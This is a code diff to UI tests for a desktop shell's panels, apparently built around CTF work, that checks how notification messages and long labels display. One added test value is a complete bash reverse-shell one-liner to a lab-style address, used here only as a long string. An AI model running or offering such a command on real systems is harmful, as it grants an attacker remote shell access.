@@ -287,12 +287,13 @@ ShellRoot {
         panel("target-back", "TargetPanel", () => { ink(); left("network-services-2"); });
         panel("target-again", "TargetPanel", () => { ink(); left("Inkblot"); });
         panel("target-first", "TargetPanel", () => { none(); left("The-Longest-Box-Name-That-Fits32"); });
-        // A message while a panel is open. Of the longest there is of both,
-        // the path gives up its middle.
+        // A message while a panel is open. A path gives up its middle, and
+        // with the longest name riso hands on, the panel's label its end.
         const ipv6 = "2001:db8:1234:5678:9abc:def0:1234:5678";
-        for (const [name, file, set, kind, label, value] of [["target", "TargetPanel", ink, "volume", "VOLUME", "65"], ["target", "TargetPanel", () => box(ipv6, "", "", "", false, false), "copied", "RHOST", ipv6],
-                ["launcher", "Launcher", ink, "copied", "SCREENSHOT", "~/ctf/inkblot/shots/20261226-151300.png"], ["looks", "LooksPanel", ink, "volume", "MUTED", "100"], ["keys", "KeysPanel", ink, "theme", "LIGHT", ""], ["power", "PowerPanel", ink, "mic", "MIC", "muted"]])
-            panel(name + "-says-" + kind, file, () => { Target.boxes = []; set(); Ui.open(name); }, () => Ui.say(kind, label, value));
+        for (const [name, file, set, ...words] of [["target-says-volume", "TargetPanel", ink, "volume", "VOLUME", "65"], ["target-says-copied", "TargetPanel", () => box(ipv6, "", "", "", false, false), "copied", "RHOST", ipv6],
+                ["launcher-says-copied", "Launcher", ink, "copied", "SCREENSHOT", "~/ctf/inkblot/shots/20261226-151300.png"], ["launcher-says-long", "Launcher", ink, "copied", "COMMAND FOR THE LISTENER", "bash -i >& /dev/tcp/10.10.14.7/9001 0>&1"],
+                ["looks-says-volume", "LooksPanel", ink, "volume", "MUTED", "100"], ["keys-says-theme", "KeysPanel", ink, "theme", "LIGHT", ""], ["power-says-mic", "PowerPanel", ink, "mic", "MIC", "muted"]])
+            panel(name, file, () => { Target.boxes = []; set(); Ui.open(name.split("-")[0]); }, () => Ui.say(...words));
         panel("looks", "LooksPanel", () => Target.boxes = []);
         panel("looks-small", "LooksPanel", none, null, 520);
         panel("looks-mid", "LooksPanel", none, null, 688);
